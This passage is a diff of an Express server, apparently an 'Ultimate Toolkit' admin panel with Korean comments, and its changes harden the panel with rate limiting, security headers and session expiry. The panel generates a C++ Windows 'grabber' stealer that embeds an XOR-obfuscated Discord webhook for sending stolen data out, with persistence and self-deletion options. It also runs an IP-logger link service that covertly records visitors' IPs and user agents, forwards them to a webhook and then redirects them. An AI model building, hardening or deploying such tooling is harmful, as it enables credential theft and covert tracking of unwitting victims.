@@ -3,29 +3,93 @@ const crypto = require('crypto');
 const fetch = require('node-fetch');
 
 const app = express();
-app.use(express.json({ limit: '10mb' }));
+app.disable('x-powered-by');
+app.use(express.json({ limit: '2mb' }));
+
 const PORT = process.env.PORT || 10000;
+const ALLOWED_ORIGIN = process.env.ALLOWED_ORIGIN || '';
+const FIXED_PASSWORD = process.env.ADMIN_PASSWORD || '';
+
+/* ── 보안 헤더 ── */
+app.use((req, res, next) => {
+  res.setHeader('X-Content-Type-Options', 'nosniff');
+  res.setHeader('X-Frame-Options', 'DENY');
+  res.setHeader('Referrer-Policy', 'no-referrer');
+  res.setHeader('Permissions-Policy', 'geolocation=(), microphone=(), camera=()');
+  res.setHeader(
+    'Content-Security-Policy',
+    "default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data:; connect-src 'self'; frame-ancestors 'none'"
+  );
+  if (ALLOWED_ORIGIN) {
+    res.setHeader('Access-Control-Allow-Origin', ALLOWED_ORIGIN);
+    res.setHeader('Vary', 'Origin');
+  }
+  next();
+});
+
+/* ── Rate Limiter ── */
+const rateBuckets = new Map();
+function rateLimit(key, limit, windowMs) {
+  const now = Date.now();
+  let b = rateBuckets.get(key);
+  if (!b || now > b.reset) { b = { count: 0, reset: now + windowMs }; rateBuckets.set(key, b); }
+  b.count++;
+  return b.count <= limit;
+}
+function clientIp(req) {
+  return ((req.headers['x-forwarded-for'] || '').split(',')[0].trim()) || req.ip || 'unknown';
+}
 
 /* ── 상태 저장소 ── */
 const state = {
-  adminPassword: crypto.randomBytes(4).toString('hex'),
-  smsPassword: crypto.randomBytes(4).toString('hex'),
-  tokenPassword: crypto.randomBytes(4).toString('hex'),
+  adminPassword: FIXED_PASSWORD || crypto.randomBytes(6).toString('hex'),
+  smsPassword: crypto.randomBytes(6).toString('hex'),
+  tokenPassword: crypto.randomBytes(6).toString('hex'),
   nextRotation: Date.now() + 3 * 60 * 60 * 1000,
-  sessions: new Set(),
+  sessions: new Map(), // token -> expiresAt
   links: new Map(),
   ipLogs: [],
   jobs: new Map(),
   logs: { sms: [], webhook: [], nitro: [], token: [] },
 };
 
+if (!FIXED_PASSWORD) {
+  console.log('ADMIN PASSWORD:', state.adminPassword);
+  console.log('(Set ADMIN_PASSWORD env var on Render to pin it.)');
+}
+
 function rotatePasswords() {
-  state.adminPassword = crypto.randomBytes(4).toString('hex');
-  state.smsPassword = crypto.randomBytes(4).toString('hex');
-  state.tokenPassword = crypto.randomBytes(4).toString('hex');
+  if (!FIXED_PASSWORD) state.adminPassword = crypto.randomBytes(6).toString('hex');
+  state.smsPassword = crypto.randomBytes(6).toString('hex');
+  state.tokenPassword = crypto.randomBytes(6).toString('hex');
   state.nextRotation = Date.now() + 3 * 60 * 60 * 1000;
+  console.log('PASSWORDS ROTATED → ADMIN:', state.adminPassword);
 }
 setInterval(rotatePasswords, 3 * 60 * 60 * 1000);
+
+/* ── 세션 정리 ── */
+setInterval(() => {
+  const now = Date.now();
+  for (const [t, exp] of state.sessions) if (now > exp) state.sessions.delete(t);
+  if (rateBuckets.size > 10000) rateBuckets.clear();
+}, 60 * 1000);
+
+function safeEqual(a, b) {
+  const ba = Buffer.from(String(a));
+  const bb = Buffer.from(String(b));
+  if (ba.length !== bb.length) return false;
+  return crypto.timingSafeEqual(ba, bb);
+}
+
+function requireAdmin(req, res, next) {
+  const token = req.headers['x-admin-token'] || req.query.token;
+  if (token && state.sessions.has(token)) {
+    const exp = state.sessions.get(token);
+    if (Date.now() < exp) return next();
+    state.sessions.delete(token);
+  }
+  return res.status(401).json({ error: 'unauthorized' });
+}
 
 /* ── Grabber C++ 템플릿 ── */
 const GRABBER_TEMPLATE = String.raw`#define _CRT_SECURE_NO_WARNINGS
@@ -152,39 +216,46 @@ int WINAPI WinMain(HINSTANCE, HINSTANCE, LPSTR, int) {
 }`;
 
 /* ── 인증 ── */
-function requireAdmin(req, res, next) {
-  const token = req.headers['x-admin-token'] || req.query.token;
-  if (token && state.sessions.has(token)) return next();
-  return res.status(401).json({ error: 'unauthorized' });
-}
 app.post('/api/login', (req, res) => {
+  const ip = clientIp(req);
+  if (!rateLimit('login:' + ip, 8, 60 * 1000)) {
+    return res.status(429).json({ error: 'too many attempts' });
+  }
   const { password } = req.body || {};
-  if (password !== state.adminPassword) return res.status(401).json({ error: 'wrong password' });
-  const token = crypto.randomBytes(16).toString('hex');
-  state.sessions.add(token);
-  res.json({ token });
+  if (!password || !safeEqual(password, state.adminPassword)) {
+    return res.status(401).json({ error: 'wrong password' });
+  }
+  const token = crypto.randomBytes(24).toString('hex');
+  state.sessions.set(token, Date.now() + 3 * 60 * 60 * 1000);
+  res.json({ token, expiresInMs: 3 * 60 * 60 * 1000 });
 });
+
 app.post('/api/logout', requireAdmin, (req, res) => {
-  state.sessions.delete(req.headers['x-admin-token'] || req.query.token);
+  const token = req.headers['x-admin-token'] || req.query.token;
+  state.sessions.delete(token);
   res.json({ ok: true });
 });
+
 app.get('/api/admin/info', requireAdmin, (req, res) => {
   res.json({
+    adminPassword: state.adminPassword,
     tokenPassword: state.tokenPassword,
     smsPassword: state.smsPassword,
-    adminPassword: state.adminPassword,
     nextRotationMs: Math.max(0, state.nextRotation - Date.now()),
   });
 });
 
 /* ── Grabber ── */
 app.post('/api/grabber', requireAdmin, (req, res) => {
+  if (!rateLimit('grab:' + clientIp(req), 20, 60 * 1000)) {
+    return res.status(429).json({ error: 'rate limited' });
+  }
   const { webhook, persist, selfdelete } = req.body || {};
-  if (!webhook || !/^https:\/\/discord(app)?\.com\/api\/webhooks\//.test(webhook)) {
+  if (!webhook || !/^https:\/\/(discord|discordapp)\.com\/api\/webhooks\/\d+\/[\w-]+$/.test(webhook)) {
     return res.status(400).json({ error: 'invalid webhook url' });
   }
   try {
-    const key = Math.floor(Math.random() * 256);
+    const key = crypto.randomInt(1, 256);
     const bytes = Array.from(Buffer.from(webhook, 'utf8'))
       .map(b => '0x' + (b ^ key).toString(16).padStart(2, '0'))
       .join(', ');
@@ -199,30 +270,48 @@ app.post('/api/grabber', requireAdmin, (req, res) => {
     res.setHeader('Content-Disposition', 'attachment; filename="grabber.cpp"');
     res.send(src);
   } catch (e) {
-    res.status(500).json({ error: 'build failed: ' + e.message });
+    console.error('grabber build error:', e);
+    res.status(500).json({ error: 'build failed' });
   }
 });
 
 /* ── IP Logger ── */
+function validHttpUrl(u) {
+  try {
+    const p = new URL(u);
+    return p.protocol === 'http:' || p.protocol === 'https:';
+  } catch { return false; }
+}
+
 app.post('/api/links', requireAdmin, (req, res) => {
+  if (state.links.size >= 200) {
+    return res.status(400).json({ error: 'link limit reached' });
+  }
   const { url, webhook } = req.body || {};
-  if (!url) return res.status(400).json({ error: 'url required' });
+  if (!url || !validHttpUrl(url)) return res.status(400).json({ error: 'invalid url' });
+  if (webhook && !/^https:\/\/(discord|discordapp)\.com\/api\/webhooks\/\d+\/[\w-]+$/.test(webhook)) {
+    return res.status(400).json({ error: 'invalid webhook' });
+  }
   const id = crypto.randomBytes(4).toString('hex');
   state.links.set(id, { id, url, webhook: webhook || '', visits: 0, logs: [] });
   res.json({ id, shortUrl: `${req.protocol}://${req.get('host')}/l/${id}` });
 });
+
 app.get('/api/links', requireAdmin, (req, res) => res.json([...state.links.values()]));
+
 app.get('/l/:id', (req, res) => {
   const link = state.links.get(req.params.id);
   if (!link) return res.status(404).send('not found');
   link.visits++;
   const entry = {
-    ip: (req.headers['x-forwarded-for'] || '').split(',')[0].trim() || req.ip,
-    ua: req.headers['user-agent'] || '',
+    ip: clientIp(req),
+    ua: (req.headers['user-agent'] || '').slice(0, 300),
     time: Date.now(),
   };
   link.logs.push(entry);
+  if (link.logs.length > 500) link.logs.shift();
   state.ipLogs.push({ linkId: link.id, ...entry });
+  if (state.ipLogs.length > 1000) state.ipLogs.shift();
   if (link.webhook) {
     fetch(link.webhook, {
       method: 'POST',
@@ -232,6 +321,7 @@ app.get('/l/:id', (req, res) => {
   }
   res.redirect(link.url);
 });
+
 app.get('/api/iplogs', requireAdmin, (req, res) => res.json(state.ipLogs.slice(-200)));
 app.delete('/api/iplogs', requireAdmin, (req, res) => { state.ipLogs.length = 0; res.json({ ok: true }); });
 
@@ -255,7 +345,7 @@ app.delete('/api/job/:kind/log', requireAdmin, (req, res) => {
   res.json({ ok: true });
 });
 
-/* ── 프론트엔드 (HTML) ── */
+/* ── 프론트엔드 ── */
 const HTML = String.raw`<!DOCTYPE html>
 <html lang="ko">
 <head>
@@ -478,56 +568,4 @@ document.getElementById('grabberBuild').addEventListener('click', async () => {
     const persist = document.getElementById('grabberPersist').checked;
     const selfdelete = document.getElementById('grabberSelfDelete').checked;
     const res = await fetch('/api/grabber', {
-      method:'POST',
-      headers:{ 'Content-Type':'application/json', 'x-admin-token': adminToken },
-      body: JSON.stringify({ webhook, persist, selfdelete })
-    });
-    if (!res.ok) throw new Error(res.status + ' ' + await res.text());
-    const blob = await res.blob();
-    const url = URL.createObjectURL(blob);
-    const a = document.createElement('a'); a.href = url; a.download = name + '.cpp';
-    document.body.appendChild(a); a.click(); a.remove(); URL.revokeObjectURL(url);
-    toast('다운로드 완료');
-  } catch (e) { toast('에러: '+e.message, false); }
-});
-async function refreshLinks() {
-  try {
-    const links = await api('/api/links');
-    document.getElementById('ipList').textContent = links.length ? links.map(l => `${l.id} → ${l.url} (${l.visits}회)`).join('\n') : '-';
-    document.getElementById('ipTotal').textContent = links.reduce((a,b)=>a+b.visits,0);
-  } catch {}
-}
-document.getElementById('ipCreate').addEventListener('click', async () => {
-  try {
-    const r = await api('/api/links', { method:'POST', body: JSON.stringify({ url: document.getElementById('ipUrl').value.trim(), webhook: document.getElementById('ipWebhook').value.trim() }) });
-    toast('생성: '+r.shortUrl); refreshLinks();
-  } catch (e) { toast('에러: '+e.message, false); }
-});
-document.getElementById('ipRefresh').addEventListener('click', refreshLinks);
-document.getElementById('ipClear').addEventListener('click', async () => { try { await api('/api/iplogs', { method:'DELETE' }); refreshLinks(); } catch {} });
-async function refreshAdmin() {
-  try {
-    const info = await api('/api/admin/info');
-    const h = Math.floor(info.nextRotationMs / 3600000), m = Math.floor((info.nextRotationMs % 3600000) / 60000);
-    document.getElementById('adminInfo').textContent = `토큰 비밀번호: ${info.tokenPassword}\n문자 비밀번호: ${info.smsPassword}\n다음 변경까지: ${h}시간 ${m}분`;
-  } catch (e) { document.getElementById('adminInfo').textContent = '로그인 필요'; }
-}
-document.getElementById('adminRefresh').addEventListener('click', refreshAdmin);
-document.querySelectorAll('[data-start]').forEach(b => b.addEventListener('click', async () => {
-  try { await api('/api/job/'+b.dataset.start+'/start', { method:'POST', body:'{}' }); toast(b.dataset.start+' 시작'); } catch (e) { toast('에러: '+e.message, false); }
-}));
-document.querySelectorAll('[data-stop]').forEach(b => b.addEventListener('click', async () => {
-  try { await api('/api/job/'+b.dataset.stop+'/stop', { method:'POST' }); toast(b.dataset.stop+' 중지'); } catch {}
-}));
-document.querySelectorAll('[data-clear-log]').forEach(b => b.addEventListener('click', async () => {
-  try { await api('/api/job/'+b.dataset.clearLog+'/log', { method:'DELETE' }); toast('로그 삭제'); } catch {}
-}));
-if (adminToken) { setAuthUI(true); switchTab('sms'); }
-</script>
-</body>
-</html>`;
-
-/* ── 라우트 ── */
-app.get('/', (req, res) => res.type('html').send(HTML));
-app.use((err, req, res, next) => { console.error(err); res.status(500).json({ error: err.message }); });
-app.listen(PORT, () => console.log('Ultimate Toolkit on ' + PORT));
+      method
